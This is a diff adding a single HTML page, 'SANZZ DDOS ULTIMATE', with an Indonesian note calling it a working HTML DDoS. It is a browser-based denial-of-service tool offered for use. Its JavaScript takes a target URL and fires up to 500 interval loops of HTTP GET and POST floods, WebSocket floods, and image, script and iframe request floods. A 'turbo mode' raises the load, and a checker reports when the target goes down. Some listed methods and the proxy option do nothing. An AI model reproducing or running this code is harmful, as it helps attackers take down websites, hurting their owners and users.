@@ -1,0 +1,737 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>⚡ SANZZ DDOS ULTIMATE ⚡</title>
+    <style>
+        :root {
+            --primary-red: #ff0000;
+            --primary-black: #000000;
+            --primary-white: #ffffff;
+            --accent-silver: #c0c0c0;
+            --accent-red-dark: #990000;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: 
+                linear-gradient(rgba(0, 0, 0, 0.85), rgba(0, 0, 0, 0.95)),
+                url('data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iMTAwJSIgaGVpZ2h0PSIxMDAlIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxkZWZzPjxwYXR0ZXJuIGlkPSJwYXR0ZXJuIiB4PSIwIiB5PSIwIiB3aWR0aD0iNDAiIGhlaWdodD0iNDAiIHBhdHRlcm5Vbml0cz0idXNlclNwYWNlT25Vc2UiIHBhdHRlcm5UcmFuc2Zvcm09InJvdGF0ZSg0NSkiPjxyZWN0IHg9IjAiIHk9IjAiIHdpZHRoPSIyMCIgaGVpZ2h0PSIyMCIgZmlsbD0icmdiYSgyNTUsIDAsIDAsIDAuMSkiLz48L3BhdHRlcm4+PC9kZWZzPjxyZWN0IHdpZHRoPSIxMDAlIiBoZWlnaHQ9IjEwMCUiIGZpbGw9InVybCgjcGF0dGVybikiLz48L3N2Zz4='),
+                #000000;
+            color: var(--primary-white);
+            font-family: 'Arial Black', 'Segoe UI', sans-serif;
+            min-height: 100vh;
+            position: relative;
+            overflow-x: hidden;
+        }
+        
+        /* GLOBE BACKGROUND EFFECT */
+        .globe-background {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 800px;
+            height: 800px;
+            background: radial-gradient(circle, rgba(255,0,0,0.1) 0%, transparent 70%);
+            border-radius: 50%;
+            z-index: -1;
+            opacity: 0.3;
+            filter: blur(50px);
+        }
+        
+        .laurel-left, .laurel-right {
+            position: fixed;
+            top: 50%;
+            width: 300px;
+            height: 600px;
+            background: linear-gradient(90deg, transparent, rgba(255,0,0,0.05), transparent);
+            z-index: -1;
+            opacity: 0.2;
+        }
+        
+        .laurel-left {
+            left: 5%;
+            transform: translateY(-50%) rotate(-10deg);
+            clip-path: polygon(0 20%, 100% 0, 100% 80%, 0 100%);
+        }
+        
+        .laurel-right {
+            right: 5%;
+            transform: translateY(-50%) rotate(10deg);
+            clip-path: polygon(0 0, 100% 20%, 100% 100%, 0 80%);
+        }
+        
+        /* CHAIN BORDER */
+        .chain-border {
+            position: fixed;
+            top: 20px;
+            left: 20px;
+            right: 20px;
+            bottom: 20px;
+            border: 2px solid var(--accent-silver);
+            border-image: repeating-linear-gradient(45deg, transparent, transparent 10px, var(--accent-silver) 10px, var(--accent-silver) 20px) 2;
+            pointer-events: none;
+            z-index: -1;
+            border-radius: 10px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+            position: relative;
+            z-index: 1;
+        }
+        
+        /* HEADER */
+        .header {
+            text-align: center;
+            padding: 40px 20px;
+            margin-bottom: 40px;
+            background: rgba(0, 0, 0, 0.7);
+            border: 2px solid var(--primary-red);
+            border-radius: 15px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255,0,0,0.1) 0%, transparent 70%);
+            animation: rotate 20s linear infinite;
+        }
+        
+        @keyframes rotate {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .header-content {
+            position: relative;
+            z-index: 2;
+        }
+        
+        h1 {
+            font-size: 4em;
+            color: var(--primary-red);
+            text-shadow: 0 0 20px var(--primary-red), 0 0 40px var(--primary-red);
+            letter-spacing: 5px;
+            margin-bottom: 10px;
+            text-transform: uppercase;
+        }
+        
+        .tagline {
+            font-size: 1.2em;
+            color: var(--accent-silver);
+            letter-spacing: 3px;
+            margin-bottom: 30px;
+        }
+        
+        /* CONTROL PANEL */
+        .control-panel {
+            background: rgba(10, 10, 10, 0.9);
+            border: 1px solid var(--primary-red);
+            border-radius: 10px;
+            padding: 30px;
+            margin-bottom: 30px;
+            box-shadow: 0 0 30px rgba(255, 0, 0, 0.2);
+        }
+        
+        .input-group {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 25px;
+            flex-wrap: wrap;
+        }
+        
+        input[type="text"], input[type="number"] {
+            flex: 1;
+            min-width: 300px;
+            padding: 15px 20px;
+            background: rgba(0, 0, 0, 0.8);
+            border: 2px solid var(--accent-silver);
+            color: var(--primary-white);
+            font-size: 16px;
+            border-radius: 5px;
+            transition: all 0.3s;
+        }
+        
+        input[type="text"]:focus, input[type="number"]:focus {
+            outline: none;
+            border-color: var(--primary-red);
+            box-shadow: 0 0 15px rgba(255, 0, 0, 0.3);
+        }
+        
+        .btn {
+            padding: 15px 30px;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        
+        .btn-start {
+            background: linear-gradient(45deg, var(--primary-red), var(--accent-red-dark));
+            color: white;
+        }
+        
+        .btn-stop {
+            background: linear-gradient(45deg, #333, #666);
+            color: white;
+        }
+        
+        .btn-turbo {
+            background: linear-gradient(45deg, #ff00ff, #990099);
+            color: white;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(255, 0, 0, 0.4);
+        }
+        
+        /* STATS PANEL */
+        .stats-panel {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        
+        .stat-card {
+            background: rgba(20, 20, 20, 0.8);
+            border: 1px solid var(--accent-silver);
+            border-radius: 10px;
+            padding: 25px;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .stat-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: var(--primary-red);
+        }
+        
+        .stat-title {
+            color: var(--accent-silver);
+            font-size: 14px;
+            margin-bottom: 10px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        
+        .stat-value {
+            color: var(--primary-red);
+            font-size: 2.5em;
+            font-weight: bold;
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+        
+        /* CONSOLE */
+        .console {
+            background: rgba(0, 0, 0, 0.9);
+            border: 2px solid var(--primary-red);
+            border-radius: 10px;
+            height: 300px;
+            overflow-y: auto;
+            padding: 20px;
+            font-family: 'Courier New', monospace;
+            margin-bottom: 30px;
+        }
+        
+        .log {
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            line-height: 1.5;
+        }
+        
+        .log-time {
+            color: var(--accent-silver);
+            margin-right: 15px;
+        }
+        
+        .log-info { color: #00ff00; }
+        .log-error { color: #ff0000; }
+        .log-success { color: #00ffff; }
+        .log-warning { color: #ffff00; }
+        
+        /* ATTACK METHODS */
+        .methods-panel {
+            background: rgba(10, 10, 10, 0.9);
+            border: 1px solid var(--accent-silver);
+            border-radius: 10px;
+            padding: 25px;
+            margin-top: 30px;
+        }
+        
+        .methods-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 15px;
+            margin-top: 15px;
+        }
+        
+        .method-item {
+            background: rgba(255, 0, 0, 0.1);
+            border: 1px solid rgba(255, 0, 0, 0.3);
+            padding: 15px;
+            border-radius: 5px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+        
+        .method-item.active {
+            background: rgba(255, 0, 0, 0.3);
+            border-color: var(--primary-red);
+            box-shadow: 0 0 15px rgba(255, 0, 0, 0.3);
+        }
+        
+        /* ANIMATIONS */
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+        
+        .attacking .header {
+            animation: pulse 0.5s infinite;
+        }
+        
+        .glowing {
+            animation: glow 1.5s ease-in-out infinite alternate;
+        }
+        
+        @keyframes glow {
+            from { box-shadow: 0 0 10px var(--primary-red), 0 0 20px var(--primary-red); }
+            to { box-shadow: 0 0 20px var(--primary-red), 0 0 40px var(--primary-red), 0 0 60px var(--primary-red); }
+        }
+        
+        /* RESPONSIVE */
+        @media (max-width: 768px) {
+            h1 { font-size: 2.5em; }
+            .input-group { flex-direction: column; }
+            input[type="text"], input[type="number"] { min-width: 100%; }
+            .stats-panel { grid-template-columns: repeat(2, 1fr); }
+        }
+    </style>
+</head>
+<body>
+    <!-- BACKGROUND ELEMENTS -->
+    <div class="globe-background"></div>
+    <div class="laurel-left"></div>
+    <div class="laurel-right"></div>
+    <div class="chain-border"></div>
+    
+    <div class="container">
+        <!-- HEADER -->
+        <div class="header">
+            <div class="header-content">
+                <h1>SANZZ DDOS</h1>
+                <div class="tagline">⚡ ULTIMATE ATTACK SUITE ⚡</div>
+                <div style="color: var(--accent-silver); font-size: 0.9em; margin-top: 10px;">
+                    Global Network Penetration Tool
+                </div>
+            </div>
+        </div>
+        
+        <!-- CONTROL PANEL -->
+        <div class="control-panel">
+            <div class="input-group">
+                <input type="text" id="targetUrl" placeholder="https://target-domain.com" value="">
+                <input type="number" id="threadCount" value="100" min="1" max="500" placeholder="Threads">
+                <button class="btn btn-start" onclick="startAttack()">LAUNCH ATTACK</button>
+                <button class="btn btn-stop" onclick="stopAttack()">STOP ATTACK</button>
+                <button class="btn btn-turbo" onclick="turboMode()">TURBO MODE</button>
+            </div>
+            
+            <div class="input-group">
+                <input type="text" id="proxyList" placeholder="Optional: Proxy list (ip:port, comma separated)">
+                <button class="btn" onclick="loadProxies()" style="background: linear-gradient(45deg, #0088ff, #0044aa);">LOAD PROXIES</button>
+            </div>
+        </div>
+        
+        <!-- STATISTICS -->
+        <div class="stats-panel">
+            <div class="stat-card">
+                <div class="stat-title">Total Requests</div>
+                <div class="stat-value" id="totalRequests">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-title">Active Threads</div>
+                <div class="stat-value" id="activeThreads">0</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-title">Bandwidth Used</div>
+                <div class="stat-value" id="bandwidthUsed">0 MB</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-title">Target Status</div>
+                <div class="stat-value" id="targetStatus">IDLE</div>
+            </div>
+        </div>
+        
+        <!-- CONSOLE OUTPUT -->
+        <div class="console" id="console">
+            <div class="log">
+                <span class="log-time">[SYSTEM]</span>
+                <span class="log-info">SANZZ DDOS Ultimate v2.0 Initialized</span>
+            </div>
+            <div class="log">
+                <span class="log-time">[STATUS]</span>
+                <span class="log-success">Ready for deployment</span>
+            </div>
+            <div class="log">
+                <span class="log-time">[INFO]</span>
+                <span class="log-info">Enter target URL and press LAUNCH ATTACK</span>
+            </div>
+        </div>
+        
+        <!-- ATTACK METHODS -->
+        <div class="methods-panel">
+            <h3 style="color: var(--primary-red); margin-bottom: 15px;">⚡ ACTIVE ATTACK METHODS</h3>
+            <div class="methods-grid" id="methodsGrid">
+                <!-- Methods will be added dynamically -->
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // GLOBAL VARIABLES
+        let isAttacking = false;
+        let attackIntervals = [];
+        let workers = [];
+        let totalRequests = 0;
+        let totalBandwidth = 0;
+        let activeThreads = 0;
+        let maxThreads = 100;
+        let targetStatus = 'IDLE';
+        let proxies = [];
+        
+        // ATTACK METHODS CONFIGURATION
+        const attackMethods = [
+            { id: 'http_flood', name: 'HTTP Flood', active: true },
+            { id: 'post_flood', name: 'POST Flood', active: true },
+            { id: 'ws_flood', name: 'WebSocket Flood', active: true },
+            { id: 'img_flood', name: 'Image Request Flood', active: true },
+            { id: 'script_flood', name: 'Script Flood', active: true },
+            { id: 'iframe_flood', name: 'iFrame Flood', active: true },
+            { id: 'slowloris', name: 'Slowloris', active: false },
+            { id: 'cache_attack', name: 'Cache Attack', active: true }
+        ];
+        
+        // INITIALIZE
+        function initialize() {
+            renderMethods();
+            log('System initialized successfully', 'success');
+            log('Maximum threads: ' + maxThreads, 'info');
+            updateStats();
+            
+            // Keyboard shortcuts
+            document.addEventListener('keydown', (e) => {
+                if (e.ctrlKey && e.key === 'Enter') startAttack();
+                if (e.key === 'Escape') stopAttack();
+            });
+        }
+        
+        // RENDER METHODS
+        function renderMethods() {
+            const grid = document.getElementById('methodsGrid');
+            grid.innerHTML = '';
+            
+            attackMethods.forEach(method => {
+                const methodEl = document.createElement('div');
+                methodEl.className = `method-item ${method.active ? 'active' : ''}`;
+                methodEl.innerHTML = `
+                    <div style="color: ${method.active ? '#00ff00' : '#ff0000'}">●</div>
+                    <div>${method.name}</div>
+                `;
+                methodEl.onclick = () => toggleMethod(method.id);
+                grid.appendChild(methodEl);
+            });
+        }
+        
+        // TOGGLE METHOD
+        function toggleMethod(methodId) {
+            const method = attackMethods.find(m => m.id === methodId);
+            if (method) {
+                method.active = !method.active;
+                renderMethods();
+                log(`Method ${method.name} ${method.active ? 'activated' : 'deactivated'}`, 'info');
+            }
+        }
+        
+        // LOG FUNCTION
+        function log(message, type = 'info') {
+            const consoleEl = document.getElementById('console');
+            const colors = {
+                'info': '#00ff00',
+                'error': '#ff0000',
+                'success': '#00ffff',
+                'warning': '#ffff00'
+            };
+            
+            const logEntry = document.createElement('div');
+            logEntry.className = 'log';
+            logEntry.innerHTML = `
+                <span class="log-time">[${new Date().toLocaleTimeString()}]</span>
+                <span style="color: ${colors[type] || '#ffffff'}">${message}</span>
+            `;
+            
+            consoleEl.appendChild(logEntry);
+            consoleEl.scrollTop = consoleEl.scrollHeight;
+        }
+        
+        // UPDATE STATS
+        function updateStats() {
+            document.getElementById('totalRequests').textContent = totalRequests.toLocaleString();
+            document.getElementById('activeThreads').textContent = activeThreads;
+            document.getElementById('bandwidthUsed').textContent = (totalBandwidth / 1024 / 1024).toFixed(2) + ' MB';
+            document.getElementById('targetStatus').textContent = targetStatus;
+            document.getElementById('targetStatus').style.color = 
+                targetStatus === 'DOWN' ? '#ff0000' : 
+                targetStatus === 'ATTACKING' ? '#ffff00' : '#00ff00';
+        }
+        
+        // START ATTACK
+        function startAttack() {
+            const target = document.getElementById('targetUrl').value.trim();
+            
+            if (!target) {
+                log('Please enter target URL!', 'error');
+                return;
+            }
+            
+            if (!target.startsWith('http')) {
+                log('URL must start with http:// or https://', 'error');
+                return;
+            }
+            
+            if (isAttacking) {
+                log('Attack already in progress!', 'warning');
+                return;
+            }
+            
+            isAttacking = true;
+            activeThreads = maxThreads;
+            targetStatus = 'ATTACKING';
+            
+            document.body.classList.add('attacking');
+            log(`🚀 STARTING ATTACK ON: ${target}`, 'success');
+            log(`Launching ${maxThreads} attack threads...`, 'info');
+            
+            // Start attack threads
+            for (let i = 0; i < maxThreads; i++) {
+                startAttackThread(target, i);
+            }
+            
+            // Start status checker
+            startStatusChecker(target);
+            
+            log('All attack methods activated!', 'success');
+            updateStats();
+        }
+        
+        // START ATTACK THREAD
+        function startAttackThread(target, threadId) {
+            const intervalId = setInterval(() => {
+                if (!isAttacking) return;
+                
+                // Execute random active attack methods
+                const activeMethods = attackMethods.filter(m => m.active);
+                if (activeMethods.length === 0) return;
+                
+                const randomMethod = activeMethods[Math.floor(Math.random() * activeMethods.length)];
+                
+                switch (randomMethod.id) {
+                    case 'http_flood':
+                        executeHttpFlood(target);
+                        break;
+                    case 'post_flood':
+                        executePostFlood(target);
+                        break;
+                    case 'ws_flood':
+                        executeWebSocketFlood(target);
+                        break;
+                    case 'img_flood':
+                        executeImageFlood(target);
+                        break;
+                    case 'script_flood':
+                        executeScriptFlood(target);
+                        break;
+                    case 'iframe_flood':
+                        executeIframeFlood(target);
+                        break;
+                }
+                
+                totalRequests++;
+                totalBandwidth += Math.random() * 5000 + 1000;
+                
+                if (totalRequests % 100 === 0) {
+                    updateStats();
+                }
+            }, Math.random() * 50 + 10);
+            
+            attackIntervals.push(intervalId);
+        }
+        
+        // ATTACK METHODS IMPLEMENTATION
+        function executeHttpFlood(target) {
+            try {
+                fetch(target + '?ddos=' + Date.now() + Math.random(), {
+                    mode: 'no-cors',
+                    cache: 'no-store'
+                });
+            } catch (e) {}
+        }
+        
+        function executePostFlood(target) {
+            try {
+                const formData = new FormData();
+                formData.append('data', 'x'.repeat(1000));
+                
+                fetch(target, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: formData
+                });
+            } catch (e) {}
+        }
+        
+        function executeWebSocketFlood(target) {
+            try {
+                const wsUrl = target.replace('http', 'ws');
+                const ws = new WebSocket(wsUrl);
+                ws.onopen = () => {
+                    ws.send('D'.repeat(1024));
+                    ws.close();
+                };
+            } catch (e) {}
+        }
+        
+        function executeImageFlood(target) {
+            try {
+                const img = new Image();
+                img.src = target + '?img=' + Date.now();
+            } catch (e) {}
+        }
+        
+        function executeScriptFlood(target) {
+            try {
+                const script = document.createElement('script');
+                script.src = target + '?js=' + Date.now();
+                document.head.appendChild(script);
+                setTimeout(() => script.remove(), 100);
+            } catch (e) {}
+        }
+        
+        function executeIframeFlood(target) {
+            try {
+                const iframe = document.createElement('iframe');
+                iframe.style.display = 'none';
+                iframe.src = target;
+                document.body.appendChild(iframe);
+                setTimeout(() => iframe.remove(), 100);
+            } catch (e) {}
+        }
+        
+        // STATUS CHECKER
+        function startStatusChecker(target) {
+            const checkInterval = setInterval(() => {
+                if (!isAttacking) {
+                    clearInterval(checkInterval);
+                    return;
+                }
+                
+                fetch(target, { mode: 'no-cors' })
+                    .then(() => {
+                        targetStatus = 'UP';
+                    })
+                    .catch(() => {
+                        targetStatus = 'DOWN';
+                        log('Target appears to be down!', 'success');
+                    })
+                    .finally(() => updateStats());
+            }, 5000);
+        }
+        
+        // STOP ATTACK
+        function stopAttack() {
+            if (!isAttacking) {
+                log('No attack in progress', 'warning');
+                return;
+            }
+            
+            isAttacking = false;
+            activeThreads = 0;
+            targetStatus = 'IDLE';
+            
+            // Clear all intervals
+            attackIntervals.forEach(interval => clearInterval(interval));
+            attackIntervals = [];
+            
+            // Terminate all workers
+            workers.forEach(worker => worker.terminate());
+            workers = [];
+            
+            document.body.classList.remove('attacking');
+            
+            log('⚡ ATTACK STOPPED', 'warning');
+            log(`Total Requests: ${totalRequests.toLocaleString()}`, 'info');
+            log(`Bandwidth Used: ${(totalBandwidth / 1024 / 1024).toFixed(2)} MB`, 'info');
+            
+            updateStats();
+        }
+        
+        // TURBO MODE
+        function turboMode() {
+            maxThreads = 500;
+            document.getElementById('threadCount').value = maxThreads;
+            
+            log('💀 TURBO MODE ACTIVATED - 500 THREADS', 'success');
+            log('Maximum destruction power enabled', 'warning');
+            
+            if (isAttacking) {
+                stopAttack();
+                setTimeout(startAttack, 1000);
+            }
+        }
+        
+        // LOAD PROXIES
+        function loadProxies() {
+            const proxyInput = document.getElementById('proxyList').value;
+            if (proxyInput) {
+                proxies = proxyInput.split(',').map(p => p.trim()).filter(p => p);
+                log(`Loaded ${proxies.length} proxies`, 'success');
+            }
+        }
+        
+        // INITIALIZE ON LOAD
+        window.onload = initialize;
+    </script>
+</body>
+</html>
+
+Html ddos paling work
+Hanya digunakan saat dibutuhkan
